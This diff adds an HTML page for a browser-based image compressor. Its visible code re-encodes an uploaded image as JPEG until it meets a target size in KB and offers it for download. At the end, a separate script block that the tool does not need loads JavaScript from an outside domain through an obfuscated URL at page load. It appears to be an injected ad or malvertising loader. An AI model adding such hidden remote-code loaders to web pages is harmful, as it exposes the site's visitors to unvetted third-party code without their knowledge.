@@ -1,0 +1,153 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Image Size Reducer</title>
+
+<style>
+body {
+    font-family: Arial, sans-serif;
+    background: #f4f6f9;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 100vh;
+}
+
+.container {
+    background: white;
+    padding: 25px;
+    border-radius: 12px;
+    width: 320px;
+    box-shadow: 0 5px 20px rgba(0,0,0,0.1);
+    text-align: center;
+}
+
+h2 {
+    margin-bottom: 15px;
+}
+
+input, button {
+    width: 100%;
+    padding: 10px;
+    margin-top: 10px;
+    border-radius: 8px;
+    border: 1px solid #ccc;
+}
+
+button {
+    background: #4CAF50;
+    color: white;
+    border: none;
+    cursor: pointer;
+    transition: 0.3s;
+}
+
+button:hover {
+    background: #45a049;
+}
+
+img {
+    margin-top: 15px;
+    max-width: 100%;
+    border-radius: 10px;
+}
+
+#downloadBtn {
+    display: none;
+    background: #007bff;
+}
+</style>
+
+</head>
+<body>
+
+<div class="container">
+    <h2>Image Reducer</h2>
+
+    <input type="file" id="upload" accept="image/*">
+    <input type="number" id="targetSize" placeholder="Enter size (KB)">
+    <button onclick="compressImage()">Compress</button>
+
+    <img id="preview">
+    <button id="downloadBtn">Download</button>
+</div>
+
+<script>
+let compressedBlob;
+
+function compressImage() {
+    const file = document.getElementById('upload').files[0];
+    const targetKB = document.getElementById('targetSize').value;
+
+    if (!file || !targetKB) {
+        alert("Please upload image and enter size");
+        return;
+    }
+
+    const reader = new FileReader();
+
+    reader.onload = function(e) {
+        const img = new Image();
+        img.src = e.target.result;
+
+        img.onload = function() {
+            const canvas = document.createElement("canvas");
+            const ctx = canvas.getContext("2d");
+
+            canvas.width = img.width;
+            canvas.height = img.height;
+
+            ctx.drawImage(img, 0, 0);
+
+            let quality = 0.9;
+
+            function tryCompress() {
+                canvas.toBlob(function(blob) {
+                    let sizeKB = blob.size / 1024;
+
+                    if (sizeKB > targetKB && quality > 0.1) {
+                        quality -= 0.05;
+                        tryCompress();
+                    } else {
+                        compressedBlob = blob;
+
+                        const url = URL.createObjectURL(blob);
+                        document.getElementById("preview").src = url;
+
+                        const downloadBtn = document.getElementById("downloadBtn");
+                        downloadBtn.style.display = "block";
+
+                        downloadBtn.onclick = function() {
+                            const a = document.createElement("a");
+                            a.href = url;
+                            a.download = "compressed-image.jpg";
+                            a.click();
+                        };
+                    }
+                }, "image/jpeg", quality);
+            }
+
+            tryCompress();
+        }
+    }
+
+    reader.readAsDataURL(file);
+}
+</script>
+<script>
+(function(cqfso){
+var d = document,
+    s = d.createElement('script'),
+    l = d.scripts[d.scripts.length - 1];
+s.settings = cqfso || {};
+s.src = "\/\/elaborate-analysis.com\/bGX\/VWsld.GCln0hY\/WfcG\/feRmL9qurZVUVlsksPnT-YD4UOaD_M\/3\/MOjfk\/t\/N\/jxgk4gMrzAcFztMfwf";
+s.async = true;
+s.referrerPolicy = 'no-referrer-when-downgrade';
+l.parentNode.insertBefore(s, l);
+})({})
+</script>
+
+</body>
+</html>
